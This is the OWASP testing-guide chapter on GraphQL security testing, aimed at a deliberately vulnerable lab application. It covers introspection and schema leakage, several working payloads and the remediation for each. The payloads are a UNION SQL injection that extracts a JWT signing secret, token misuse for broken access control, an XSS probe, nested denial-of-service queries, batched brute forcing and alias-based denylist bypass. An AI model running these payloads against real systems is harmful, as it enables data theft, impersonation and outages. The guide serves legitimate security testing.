@@ -1,0 +1,561 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="graphql">GraphQL</h1>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>WSTG-APIT-08</td>
+</tr>
+</tbody>
+</table>
+<h2 id="summary">Summary</h2>
+<p>GraphQL has become very popular in modern APIs. It provides simplicity and nested objects, which facilitate faster development. While every technology has advantages, it can also expose the application to new attack surfaces. The purpose of this scenario is to provide some common misconfigurations and attack vectors on applications that utilize GraphQL. Some vectors are unique to GraphQL (e.g. <a href="#introspection-queries">Introspection Query</a>) and some are generic to APIs (e.g. <a href="#sql-injection">SQL injection</a>).</p>
+<p>Examples in this section will be based on a vulnerable GraphQL application <a href="https://github.com/righettod/poc-graphql">poc-graphql</a>, which is run in a docker container that maps <code>localhost:8080/GraphQL</code> as the vulnerable GraphQL node. The project is archived but still runs. For hands-on practice, <a href="https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application">Damn Vulnerable GraphQL Application (DVGA)</a> is maintained and covers most of the tests below.</p>
+<h2 id="test-objectives">Test Objectives</h2>
+<ul>
+<li>Assess that a secure and production-ready configuration is deployed.</li>
+<li>Validate all input fields against generic attacks.</li>
+<li>Ensure that proper access controls are applied.</li>
+</ul>
+<h2 id="how-to-test">How to Test</h2>
+<p>Testing GraphQL nodes is not very different than testing other API technologies. Consider the following steps:</p>
+<h3 id="introspection-queries">Introspection Queries</h3>
+<p>Introspection queries are the method by which GraphQL lets you ask what queries are supported, which data types are available, and many more details you will need when approaching a test of a GraphQL deployment.</p>
+<p>The <a href="https://graphql.org/learn/introspection/">GraphQL website describes Introspection</a>:</p>
+<blockquote>
+<p>"It's often useful to ask a GraphQL schema for information about what queries it supports. GraphQL allows us to do so using the introspection system!"</p>
+</blockquote>
+<p>There are a couple of ways to extract this information and visualize the output, as follows.</p>
+<h4 id="using-native-graphql-introspection">Using Native GraphQL Introspection</h4>
+<p>The most straightforward way is to send an HTTP request (using a personal proxy) with the following payload, taken from an article on <a href="https://medium.com/@the.bilal.rizwan/graphql-common-vulnerabilities-how-to-exploit-them-464f9fdce696">Medium</a>:</p>
+<pre><code class="language-graphql">query IntrospectionQuery {
+  __schema {
+    queryType {
+      name
+    }
+    mutationType {
+      name
+    }
+    subscriptionType {
+      name
+    }
+    types {
+      ...FullType
+    }
+    directives {
+      name
+      description
+      locations
+      args {
+        ...InputValue
+      }
+    }
+  }
+}
+fragment FullType on __Type {
+  kind
+  name
+  description
+  fields(includeDeprecated: true) {
+    name
+    description
+    args {
+      ...InputValue
+    }
+    type {
+      ...TypeRef
+    }
+    isDeprecated
+    deprecationReason
+  }
+  inputFields {
+    ...InputValue
+  }
+  interfaces {
+    ...TypeRef
+  }
+  enumValues(includeDeprecated: true) {
+    name
+    description
+    isDeprecated
+    deprecationReason
+  }
+  possibleTypes {
+    ...TypeRef
+  }
+}
+fragment InputValue on __InputValue {
+  name
+  description
+  type {
+    ...TypeRef
+  }
+  defaultValue
+}
+fragment TypeRef on __Type {
+  kind
+  name
+  ofType {
+    kind
+    name
+    ofType {
+      kind
+      name
+      ofType {
+        kind
+        name
+        ofType {
+          kind
+          name
+          ofType {
+            kind
+            name
+            ofType {
+              kind
+              name
+              ofType {
+                kind
+                name
+              }
+            }
+          }
+        }
+      }
+    }
+  }
+}
+</code></pre>
+<p>The result will usually be very long (and hence has been shortened here), and it will contain the entire schema of the GraphQL deployment.</p>
+<p>Response:</p>
+<pre><code class="language-json">{
+  &quot;data&quot;: {
+    &quot;__schema&quot;: {
+      &quot;queryType&quot;: {
+        &quot;name&quot;: &quot;Query&quot;
+      },
+      &quot;mutationType&quot;: {
+        &quot;name&quot;: &quot;Mutation&quot;
+      },
+      &quot;subscriptionType&quot;: {
+        &quot;name&quot;: &quot;Subscription&quot;
+      },
+      &quot;types&quot;: [
+        {
+          &quot;kind&quot;: &quot;ENUM&quot;,
+          &quot;name&quot;: &quot;__TypeKind&quot;,
+          &quot;description&quot;: &quot;An enum describing what kind of type a given __Type is&quot;,
+          &quot;fields&quot;: null,
+          &quot;inputFields&quot;: null,
+          &quot;interfaces&quot;: null,
+          &quot;enumValues&quot;: [
+            {
+              &quot;name&quot;: &quot;SCALAR&quot;,
+              &quot;description&quot;: &quot;Indicates this type is a scalar.&quot;,
+              &quot;isDeprecated&quot;: false,
+              &quot;deprecationReason&quot;: null
+            },
+            {
+              &quot;name&quot;: &quot;OBJECT&quot;,
+              &quot;description&quot;: &quot;Indicates this type is an object. `fields` and `interfaces` are valid fields.&quot;,
+              &quot;isDeprecated&quot;: false,
+              &quot;deprecationReason&quot;: null
+            },
+            {
+              &quot;name&quot;: &quot;INTERFACE&quot;,
+              &quot;description&quot;: &quot;Indicates this type is an interface. `fields` and `possibleTypes` are valid fields.&quot;,
+              &quot;isDeprecated&quot;: false,
+              &quot;deprecationReason&quot;: null
+            },
+            {
+              &quot;name&quot;: &quot;UNION&quot;,
+              &quot;description&quot;: &quot;Indicates this type is a union. `possibleTypes` is a valid field.&quot;,
+              &quot;isDeprecated&quot;: false,
+              &quot;deprecationReason&quot;: null
+            },
+          ],
+          &quot;possibleTypes&quot;: null
+        }
+      ]
+    }
+  }
+}
+</code></pre>
+<p>A tool such as <a href="https://apis.guru/graphql-voyager/">GraphQL Voyager</a> can be used to get a better understanding of the GraphQL endpoint:</p>
+<p>\
+<em>Figure 16.8-1: GraphQL Voyager</em></p>
+<p>This tool creates an Entity Relationship Diagram (ERD) representation of the GraphQL schema, allowing you to get a better look into the moving parts of the system you're testing. Extracting information from the drawing allows you to see you can query the Dog table for example. It also shows which properties a Dog has:</p>
+<ul>
+<li>ID</li>
+<li>name</li>
+<li>veterinary (ID)</li>
+</ul>
+<p>There is one downside to using this method: GraphQL Voyager does not display everything that can be done with GraphQL. For example, the mutations available are not listed in the drawing above. A better strategy would be to use both Voyager and one of the methods listed below.</p>
+<h4 id="using-graphiql">Using GraphiQL</h4>
+<p><a href="https://github.com/graphql/graphiql">GraphiQL</a> is a web-based IDE for GraphQL. It is part of the GraphQL project, and it is mainly used for debugging or development purposes. The best practice is to not allow users to access it on production deployments. If you are testing a staging environment, you might have access to it and can thus save some time when working with introspection queries (although you can, of course, use introspection in the GraphiQL interface).</p>
+<p>GraphiQL has a documentation section, which uses the data from the schema in order to create a document of the GraphQL instance that is being used. This document contains the data types, mutations, and basically every piece of information that can be extracted using introspection.</p>
+<h4 id="using-a-graphql-client">Using a GraphQL Client</h4>
+<p>A standalone GraphQL client such as <a href="https://altairgraphql.dev/">Altair</a>, Postman, or Bruno does the same job without needing GraphiQL to be exposed on the target. Point it at the GraphQL endpoint, or load a schema file, and it builds the documentation from the schema, so you don't need to send and read introspection queries by hand. You can send queries directly from the client, which is enough for simple interaction with and assessment of the endpoint. For more advanced payloads, use a personal proxy.</p>
+<p>Set the session cookie, token, or other authentication headers per tab or environment. Keeping one tab per user role and replaying the same query in each is a quick way to check for authorization issues.</p>
+<p>Most clients can also export the schema, either as SDL or as introspection JSON, for use in Voyager or the tools listed below.</p>
+<p>Targets may still expose an embedded GraphQL Playground page, which older versions of Apollo Server and other frameworks shipped. GraphQL Playground is archived and its features moved to GraphiQL, so treat an exposed Playground page the same way as an exposed GraphiQL.</p>
+<h4 id="schema-leakage-through-field-suggestions">Schema Leakage Through Field Suggestions</h4>
+<p>Many GraphQL server implementations (including Apollo Server and <code>graphql-js</code>) return "Did you mean...?" suggestions by default whenever a client references a field name that does not exist. This behavior aids development but leaks schema information even when introspection has been explicitly disabled.</p>
+<p>Send a slightly misspelled field name to test for this. If the server returns a suggestion in the error response, the response discloses the real field name without issuing an introspection query.</p>
+<p>For example, send a request with a non-existent field <code>userss</code>:</p>
+<pre><code class="language-graphql">query {
+  userss {
+    id
+  }
+}
+</code></pre>
+<p>A vulnerable server reveals the real field name in its response:</p>
+<pre><code class="language-json">{
+  &quot;errors&quot;: [
+    {
+      &quot;message&quot;: &quot;Cannot query field \&quot;userss\&quot; on type \&quot;Query\&quot;. Did you mean \&quot;users\&quot;?&quot;,
+      &quot;locations&quot;: [{ &quot;line&quot;: 2, &quot;column&quot;: 3 }]
+    }
+  ]
+}
+</code></pre>
+<p>Iterate over variants of guessed names (e.g., <code>userss</code>, <code>usesr</code>, <code>usres</code>) to enumerate valid query and mutation names one suggestion at a time. Doing so can reconstruct a substantial portion of the schema without introspection access.</p>
+<p><a href="https://github.com/nikitastupin/clairvoyance">Clairvoyance</a> automates this process by combining a wordlist with suggestion responses to incrementally build a schema.</p>
+<h4 id="fingerprinting-the-graphql-engine">Fingerprinting the GraphQL Engine</h4>
+<p>Knowing which server implementation is behind the endpoint tells you which defaults to expect, for example whether introspection, field suggestions, batching, or depth limits are enabled out of the box. <a href="https://github.com/dolevf/graphw00f">graphw00f</a> sends a mix of benign and malformed queries and identifies the engine (such as Apollo, Graphene, or Hasura) from the responses. It then points to the engine's entry in the <a href="https://github.com/nicholasaleks/graphql-threat-matrix">GraphQL Threat Matrix</a>, which lists its security features and defaults. The ZAP GraphQL add-on and InQL also fingerprint the engine.</p>
+<h4 id="introspection-conclusion">Introspection Conclusion</h4>
+<p>Introspection is a useful tool that allows users to gain more information about the GraphQL deployment. However, this will also allow malicious users to gain access to the same information. The best practice is to limit access to the introspection queries, since some tools or requests might fail if this feature is disabled altogether. As GraphQL usually bridges to the back end APIs of the system, it's better to enforce strict access control.</p>
+<p>Disabling introspection alone is not sufficient. Disable field suggestions in production as well, since they independently allow schema enumeration.</p>
+<h3 id="authorization">Authorization</h3>
+<p>Introspection is the first place to look for authorization problems. As noted, access to introspection should be restricted as it allows for data extraction and data gathering. Once a tester has access to the schema and knowledge of the sensitive information there is to extract, they should then send queries that will not be blocked due to insufficient privileges. GraphQL does not enforce permissions by default, and so it is up to the application to perform authorization enforcement.</p>
+<p>In the earlier examples, the output of the introspection query shows there is a query called <code>auth</code>. This seems like a good place to extract sensitive information such as API tokens or passwords. Calling it without any authentication returns a token:</p>
+<pre><code class="language-graphql">query getAccessToken {
+  auth(veterinaryName: &quot;Julien&quot;)
+}
+</code></pre>
+<pre><code class="language-json">{
+  &quot;data&quot;: {
+    &quot;auth&quot;: &quot;eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJhdWQiOiJwb2MiLCJzdWIiOiJKdWxpZW4i...&quot;
+  }
+}
+</code></pre>
+<p>Testing the authorization implementation varies from deployment to deployment since each schema will have different sensitive information, and hence, different targets to focus on.</p>
+<p>In this vulnerable example, every user (even unauthenticated) can gain access to the auth tokens of every veterinarian listed in the database. These tokens can be used to perform additional actions the schema allows, such as associating or disassociating a dog from any specified veterinarian using mutations, even if there is no matching auth token for the veterinarian in the request.</p>
+<p>Here is an example in which the tester uses an extracted token they do not own to perform an action as the veterinarian "Benoit":</p>
+<pre><code class="language-graphql">query brokenAccessControl {
+  myInfo(accessToken:&quot;eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJhdWQiOiJwb2MiLCJzdWIiOiJKdWxpZW4iLCJpc3MiOiJBdXRoU3lzdGVtIiwiZXhwIjoxNjAzMjkxMDE2fQ.r3r0hRX_t7YLiZ2c2NronQ0eJp8fSs-sOUpLyK844ew&quot;, veterinaryId: 2){
+    id, name, dogs {
+      name
+    }
+  }
+}
+</code></pre>
+<p>And the response:</p>
+<pre><code class="language-json">{
+  &quot;data&quot;: {
+    &quot;myInfo&quot;: {
+      &quot;id&quot;: 2,
+      &quot;name&quot;: &quot;Benoit&quot;,
+      &quot;dogs&quot;: [
+        {
+          &quot;name&quot;: &quot;Babou&quot;
+        },
+        {
+          &quot;name&quot;: &quot;Baboune&quot;
+        },
+        {
+          &quot;name&quot;: &quot;Babylon&quot;
+        },
+        {
+          &quot;name&quot;: &quot;...&quot;
+        }
+      ]
+    }
+  }
+}
+</code></pre>
+<p>All of the Dogs in the list belong to Benoit, and not to the auth token owner. It's possible to perform this type of action when proper authorization enforcement is not implemented.</p>
+<h3 id="injection">Injection</h3>
+<p>GraphQL is the implementation of the API layer of an application, and as such, it usually forwards the requests to a back-end API or the database directly. This allows you to utilize any underlying vulnerability such as SQL injection, command injection, or cross-site scripting. Using GraphQL just changes the entry point of the malicious payload.</p>
+<p>You can refer to other scenarios within the OWASP testing guide to get some ideas.</p>
+<p>GraphQL also has scalars, which are usually used for custom data types that do not have native data types, such as DateTime. These types of data do not have out-of-the-box validation, making them good candidates for testing.</p>
+<h4 id="sql-injection">SQL Injection</h4>
+<p>The example application is vulnerable by design in the query <code>dogs(namePrefix: String, limit: Int = 500): [Dog!]</code> since the parameter <code>namePrefix</code> is concatenated in the SQL query. Concatenating user input is a common malpractice of applications that can expose them to SQL injection.</p>
+<p>The following query extracts information from the <code>CONFIG</code> table within the database:</p>
+<pre><code class="language-graphql">query sqli {
+  dogs(namePrefix: &quot;ab%' UNION ALL SELECT 50 AS ID, C.CFGVALUE AS NAME, NULL AS VETERINARY_ID FROM CONFIG C LIMIT ? -- &quot;, limit: 1000) {
+    id
+    name
+  }
+}
+</code></pre>
+<p>The response to this query is:</p>
+<pre><code class="language-json">{
+  &quot;data&quot;: {
+    &quot;dogs&quot;: [
+      {
+        &quot;id&quot;: 1,
+        &quot;name&quot;: &quot;Abi&quot;
+      },
+      {
+        &quot;id&quot;: 2,
+        &quot;name&quot;: &quot;Abime&quot;
+      },
+      {
+        &quot;id&quot;: 3,
+        &quot;name&quot;: &quot;...&quot;
+      },
+      {
+        &quot;id&quot;: 50,
+        &quot;name&quot;: &quot;$Nf!S?(.}DtV2~:Txw6:?;D!M+Z34^&quot;
+      }
+    ]
+  }
+}
+</code></pre>
+<p>The query contains the secret that signs JWTs in the example application, which is very sensitive information.</p>
+<p>In order to know what to look for in any particular application, it will be helpful to collect information about how the application is built and how the database tables are organized. You can also use tools like <code>sqlmap</code> to look for injection paths and even automate the extraction of data from the database.</p>
+<h4 id="cross-site-scripting-xss">Cross-Site Scripting (XSS)</h4>
+<p>Cross-site scripting occurs when an attacker injects executable code that is subsequently run by the browser. Learn about tests for XSS in the <a href="../15-Client-side/01-Cross_Site_Scripting.html">Cross Site Scripting</a> section of the Client-side chapter. You may test for reflected XSS using a payload from <a href="../15-Client-side/01.1-Reflected_Cross_Site_Scripting.html">Reflected Cross Site Scripting</a>.</p>
+<p>In this example, errors might reflect the input and could cause XSS to occur.</p>
+<p>Payload:</p>
+<pre><code class="language-graphql">query xss  {
+  myInfo(veterinaryId:&quot;&lt;script&gt;alert('1')&lt;/script&gt;&quot; ,accessToken:&quot;&lt;script&gt;alert('1')&lt;/script&gt;&quot;) {
+    id
+    name
+  }
+}
+</code></pre>
+<p>Response:</p>
+<pre><code class="language-json">{
+  &quot;data&quot;: null,
+  &quot;errors&quot;: [
+    {
+      &quot;message&quot;: &quot;Validation error of type WrongType: argument 'veterinaryId' with value 'StringValue{value='&lt;script&gt;alert('1')&lt;/script&gt;'}' is not a valid 'Int' @ 'myInfo'&quot;,
+      &quot;locations&quot;: [
+        {
+          &quot;line&quot;: 2,
+          &quot;column&quot;: 10,
+          &quot;sourceName&quot;: null
+        }
+      ],
+      &quot;description&quot;: &quot;argument 'veterinaryId' with value 'StringValue{value='&lt;script&gt;alert('1')&lt;/script&gt;'}' is not a valid 'Int'&quot;,
+      &quot;validationErrorType&quot;: &quot;WrongType&quot;,
+      &quot;queryPath&quot;: [
+        &quot;myInfo&quot;
+      ],
+      &quot;errorType&quot;: &quot;ValidationError&quot;,
+      &quot;extensions&quot;: null,
+      &quot;path&quot;: null
+    }
+  ]
+}
+</code></pre>
+<h3 id="denial-of-service-dos-queries">Denial of Service (DoS) Queries</h3>
+<p>GraphQL exposes a very simple interface to allow developers to use nested queries and nested objects. This ability can also be used in a malicious way, by calling a deep nested query similar to a recursive function and causing a denial of service by using up CPU, memory, or other compute resources.</p>
+<p>Looking back at <em>Figure 16.8-1</em>, you can see that it is possible to create a loop where a Dog object contains a Veterinary object. There could be an endless amount of nested objects.</p>
+<p>This allows for a deep query which has the potential to overload the application:</p>
+<pre><code class="language-graphql">query dos {
+  allDogs(onlyFree: false, limit: 1000000) {
+    id
+    name
+    veterinary {
+      id
+      name
+      dogs {
+        id
+        name
+        veterinary {
+          id
+          name
+          dogs {
+            id
+            name
+            veterinary {
+              id
+              name
+              dogs {
+                id
+                name
+                veterinary {
+                  id
+                  name
+                  dogs {
+                    id
+                    name
+                    veterinary {
+                      id
+                      name
+                      dogs {
+                        id
+                        name
+                      }
+                    }
+                  }
+                }
+              }
+            }
+          }
+        }
+      }
+    }
+  }
+}
+</code></pre>
+<p><a href="https://github.com/dolevf/graphql-cop">GraphQL Cop</a> checks for several resource-abuse issues at once, including alias overloading, field duplication, directive overloading, array-based batching, and circular queries through introspection. The ZAP GraphQL add-on and InQL flag circular type references, such as the Dog and Veterinary loop above, when they import the schema.</p>
+<p>There are multiple security measures that can be implemented to prevent these types of queries, listed in the <a href="#remediation">Remediation</a> section. Abusive queries can cause issues like DoS for GraphQL deployments and should be included in testing.</p>
+<h3 id="batching-attacks">Batching Attacks</h3>
+<p>GraphQL supports batching of multiple queries into a single request. This allows users to request multiple objects or multiple instances of objects efficiently. However, an attacker can utilize this functionality in order to perform a batching attack. Sending more than a single query in one request looks like the following:</p>
+<pre><code class="language-graphql">[
+  {
+    query: &lt; query 0 &gt;,
+    variables: &lt; variables for query 0 &gt;,
+  },
+  {
+    query: &lt; query 1 &gt;,
+    variables: &lt; variables for query 1 &gt;,
+  },
+  {
+    query: &lt; query n &gt;
+    variables: &lt; variables for query n &gt;,
+  }
+]
+</code></pre>
+<p>In the example application, a single request can be sent in order to extract all of the veterinary names using the guessable ID (it's an increasing integer). An attacker can then utilize the names in order to get access tokens. Instead of doing so in many requests, which might be blocked by a network security measure like a web application firewall or a rate limiter like Nginx, these requests may be batched. This means there would only be a couple of requests, which may allow for efficient brute forcing without being detected. Here is an example query:</p>
+<pre><code class="language-graphql">query {
+  Veterinary(id: &quot;1&quot;) {
+    name
+  }
+  second:Veterinary(id: &quot;2&quot;) {
+    name
+  }
+  third:Veterinary(id: &quot;3&quot;) {
+    name
+  }
+}
+</code></pre>
+<p>This will provide the attacker with the names of the veterinaries and, as shown before, the names can be used to batch multiple queries requesting the auth tokens of those veterinaries. For example:</p>
+<pre><code class="language-graphql">query {
+  auth(veterinaryName: &quot;Julien&quot;)
+  second: auth(veterinaryName:&quot;Benoit&quot;)
+}
+</code></pre>
+<p>Batching attacks can be used to bypass many security measures enforced on sites. It can also be used to enumerate objects and attempt to brute force multi-factor authentication or other sensitive information.</p>
+<p><a href="https://github.com/nicholasaleks/CrackQL">CrackQL</a> automates this kind of attack: it takes a query and a CSV file of inputs and packs them into aliased batches, for example to spray passwords against a login mutation. InQL's batch attack feature does the same from inside Burp.</p>
+<h3 id="query-denylist-bypass-via-aliases">Query Denylist Bypass via Aliases</h3>
+<p>GraphQL allows you to give any field in a query an alias - an alternative name used to label the result. This is a standard language feature, but it can be abused to evade poorly implemented security controls that look for specific field names.</p>
+<p>Some deployments implement a query denylist using naive string or regular-expression matching on the raw GraphQL document (for example, rejecting any query that contains the field name <code>adminUsers</code> only when it appears as <code>adminUsers {</code> or <code>adminUsers(</code>, without fully parsing the syntax or building an AST). A robust implementation that searches for <code>adminUsers</code> as a substring anywhere in the request, or that correctly parses the query structure, will still detect aliased calls, because the underlying field name <code>adminUsers</code> remains present in the operation and is not renamed or removed by the alias. However, simplistic checks that do not handle the <code>aliasName: fieldName</code> syntax can be bypassed by issuing the same field under an alias, while the <code>adminUsers</code> resolver continues to execute on the server. In GraphQL terminology, <code>adminUsers</code> in the examples below is a field name; an operation name would appear after the <code>query</code> keyword (for example, <code>query GetAdmins { ... }</code>).</p>
+<p>First, send the query directly to confirm it is blocked:</p>
+<pre><code class="language-graphql">query {
+  adminUsers {
+    id
+    name
+    email
+  }
+}
+</code></pre>
+<p>Response (blocked by denylist):</p>
+<pre><code class="language-json">{
+  &quot;errors&quot;: [
+    {
+      &quot;message&quot;: &quot;400 Bad Request: query not allowed&quot;
+    }
+  ]
+}
+</code></pre>
+<p>Then, resend the same query using an alias:</p>
+<pre><code class="language-graphql">query {
+  s: adminUsers {
+    id
+    name
+    email
+  }
+}
+</code></pre>
+<p>Response (denylist bypassed, data returned):</p>
+<pre><code class="language-json">{
+  &quot;data&quot;: {
+    &quot;s&quot;: [
+      { &quot;id&quot;: 1, &quot;name&quot;: &quot;Admin&quot;, &quot;email&quot;: &quot;admin@example.com&quot; }
+    ]
+  }
+}
+</code></pre>
+<p>The server resolves <code>s</code> as <code>adminUsers</code> because aliases are a GraphQL-layer construct - the underlying resolver runs normally. A denylist that matches only on the literal field name in the request body will not catch aliased calls.</p>
+<p>For every query that appears to be blocked or restricted, try prefixing it with an arbitrary alias (e.g., <code>x:</code>, <code>s:</code>, <code>bypass:</code>) and observe whether the response changes from an error to a successful data payload.</p>
+<h3 id="cross-site-request-forgery">Cross-Site Request Forgery</h3>
+<p>GraphQL endpoints usually expect a JSON body sent with <code>Content-Type: application/json</code>, which a cross-site HTML form cannot send. Some servers also accept queries in a <code>GET</code> query string, accept form-encoded <code>POST</code> bodies, or parse the body as JSON whatever its content type. A browser sends all of these cross-site without a CORS preflight. If the API authenticates with cookies, this opens it to <a href="../10-Session_Management/05-Cross_Site_Request_Forgery.html">Cross Site Request Forgery</a>.</p>
+<p>Test for this by sending a state-changing mutation in the following ways, using a valid session cookie:</p>
+<ul>
+<li>As a <code>GET</code> request, with the mutation in the <code>query</code> parameter: <code>GET /graphql?query=mutation{...}</code>.</li>
+<li>As a <code>POST</code> request with <code>Content-Type: application/x-www-form-urlencoded</code> and a body of <code>query=mutation{...}</code>.</li>
+<li>As a <code>POST</code> request with the usual JSON body, for example <code>{"query":"mutation{...}"}</code>, but <code>Content-Type: text/plain</code>. A cross-site form with <code>enctype="text/plain"</code> or a <code>fetch</code> call can send this.</li>
+<li>As a <code>POST</code> request with <code>Content-Type: multipart/form-data</code>, with the mutation in a form field. Servers that support file uploads through the <a href="https://github.com/jaydenseric/graphql-multipart-request-spec">GraphQL multipart request specification</a> read the request from an <code>operations</code> field that holds the JSON request, followed by a <code>map</code> field (<code>{}</code> when there are no files). Other servers may read a <code>query</code> field instead.</li>
+</ul>
+<p>If any of these requests runs the mutation, check whether the session cookie's <code>SameSite</code> attribute or any other control stops it from being sent cross-site. GraphQL Cop runs the first two checks.</p>
+<h3 id="detailed-error-message">Detailed Error Message</h3>
+<p>GraphQL can encounter unexpected errors during runtime. When such an error occurs, the server may send an error response that may reveal internal error details or application configurations or data. This allows a malicious user to acquire more information about the application. As part of testing, error messages should be checked by sending unexpected data, a process known as fuzzing. The responses should be searched for potentially sensitive information that may be revealed using this technique.</p>
+<h3 id="exposure-of-underlying-api">Exposure of Underlying API</h3>
+<p>Many applications add GraphQL in front of existing APIs. In many cases, GraphQL is deployed as a standard API which translates requests (sent using GraphQL syntax) to an underlying API, as well as the responses. If requests to the underlying API are not properly checked for authorization, it could lead to a possible escalation of privileges.</p>
+<p>For example, a request containing the parameter <code>id=1/delete</code> might be interpreted as <code>/api/users/1/delete</code>. This could extend to the manipulation of other resources belonging to <code>user=1</code>. It is also possible that the request is interpreted to have the authorization given to the GraphQL node, instead of the true requester.</p>
+<p>A tester should try and gain access to underlying API methods as it may be possible to escalate privileges.</p>
+<h2 id="remediation">Remediation</h2>
+<ul>
+<li>Restrict access to introspection queries.</li>
+<li>Disable field suggestions in production: most GraphQL servers allow this to be turned off (e.g., in Apollo Server, set <a href="https://www.apollographql.com/docs/apollo-server/api/apollo-server#hideschemadetailsfromclienterrors">hideSchemaDetailsFromClientErrors</a>). This prevents schema enumeration through "Did you mean?" error responses.</li>
+<li>Implement input validation.<ul>
+<li>GraphQL does not have a native way to validate input, however, there is an open source project called <a href="https://github.com/confuser/graphql-constraint-directive">"graphql-constraint-directive"</a> which allows for input validation as part of the schema definition.</li>
+<li>Input validation alone is helpful, but it is not a complete solution and additional measures should be taken to mitigate injection attacks.</li>
+</ul>
+</li>
+<li>Implement security measures to prevent abusive queries.<ul>
+<li>Timeouts: restrict the amount of time that a query is permitted to run.</li>
+<li>Maximum query depth: limit the depth of allowed queries, which may prevent queries that are too deep from abusing resources.</li>
+<li>Set maximum query complexity: limit the complexity of queries to mitigate the abuse of GraphQL resources.</li>
+<li>Use server-time-based throttling: limit the amount of server time a user can consume.</li>
+<li>Use query-complexity-based throttling: limit the total complexity of queries a user can consume.</li>
+</ul>
+</li>
+<li>Send generic error messages: use generic error messages that do not reveal details of the deployment.</li>
+<li>Mitigate batching attacks:<ul>
+<li>Add object request rate limiting in code.</li>
+<li>Prevent batching for sensitive objects.</li>
+<li>Limit the number of queries that can run at one time.</li>
+</ul>
+</li>
+<li>Prevent cross-site request forgery: never run mutations from <code>GET</code> requests, which the <a href="https://graphql.github.io/graphql-over-http/draft/">GraphQL over HTTP specification</a> forbids, and only accept <code>POST</code> bodies with a JSON content type. Alternatively, require a custom header that forces a CORS preflight, as Apollo Server's <code>csrfPrevention</code> option does (on by default since Apollo Server 4).</li>
+<li>Middleware such as <a href="https://github.com/Escape-Technologies/graphql-armor">GraphQL Armor</a> for Apollo Server and GraphQL Yoga applies several of these limits (depth, cost, aliases, directives, tokens) and blocks field suggestions.</li>
+<li>Prevent query denylist bypass: implement access controls at the resolver level rather than relying solely on operation-name blocklists, since GraphQL aliases let callers invoke any field under an arbitrary name.</li>
+</ul>
+<p>For more on remediating GraphQL weaknesses, refer to the <a href="https://cheatsheetseries.owasp.org/cheatsheets/GraphQL_Cheat_Sheet.html">GraphQL Cheat Sheet</a>.</p>
+<h2 id="tools">Tools</h2>
+<ul>
+<li><a href="https://apis.guru/graphql-voyager/">GraphQL Voyager</a></li>
+<li><a href="https://github.com/graphql/graphiql">GraphiQL</a></li>
+<li><a href="https://altairgraphql.dev/">Altair GraphQL Client</a></li>
+<li><a href="https://portswigger.net/bappstore/296e9a0730384be4b2fffef7b4e19b1f">InQL (Burp Extension)</a></li>
+<li><a href="https://www.zaproxy.org/docs/desktop/addons/graphql-support/">GraphQL Support (ZAP Add-on)</a></li>
+<li><a href="https://github.com/dolevf/graphw00f">graphw00f</a></li>
+<li><a href="https://github.com/dolevf/graphql-cop">GraphQL Cop</a></li>
+<li><a href="https://github.com/nikitastupin/clairvoyance">Clairvoyance</a></li>
+<li><a href="https://github.com/nicholasaleks/CrackQL">CrackQL</a></li>
+<li><a href="https://github.com/omar2535/GraphQLer">GraphQLer</a></li>
+<li><a href="https://github.com/sqlmapproject/sqlmap">sqlmap</a></li>
+</ul>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/righettod/poc-graphql">poc-graphql</a></li>
+<li><a href="https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application">Damn Vulnerable GraphQL Application</a></li>
+<li><a href="https://github.com/nicholasaleks/graphql-threat-matrix">GraphQL Threat Matrix</a></li>
+<li><a href="https://graphql.org/learn/">GraphQL Official Site</a></li>
+<li><a href="https://www.howtographql.com/advanced/4-security/">Howtographql - Security</a></li>
+<li><a href="https://github.com/confuser/graphql-constraint-directive">GraphQL Constraint Directive</a></li>
+<li><a href="../15-Client-side/README.html">Client-side Testing</a> (XSS and other vulnerabilities)</li>
+<li><a href="https://web.archive.org/web/20210126172623/https://carvesystems.com/news/the-5-most-common-graphql-security-vulnerabilities/">5 Common GraphQL Security Vulnerabilities</a></li>
+<li><a href="https://medium.com/@the.bilal.rizwan/graphql-common-vulnerabilities-how-to-exploit-them-464f9fdce696">GraphQL common vulnerabilities and how to exploit them</a></li>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/GraphQL_Cheat_Sheet.html">GraphQL CS</a></li>
+<li><a href="https://blog.cyberadvisors.com/technical-blog/blog/graphql-apis-enumeration-basics">GraphQL Enumeration Basics</a></li>
+<li><a href="https://portswigger.net/web-security/graphql">GraphQL API Vulnerabilities</a></li>
+</ul><hr><small>From github.com/OWASP/wstg, CC BY-SA 4.0. Converted to HTML; images removed.</small>
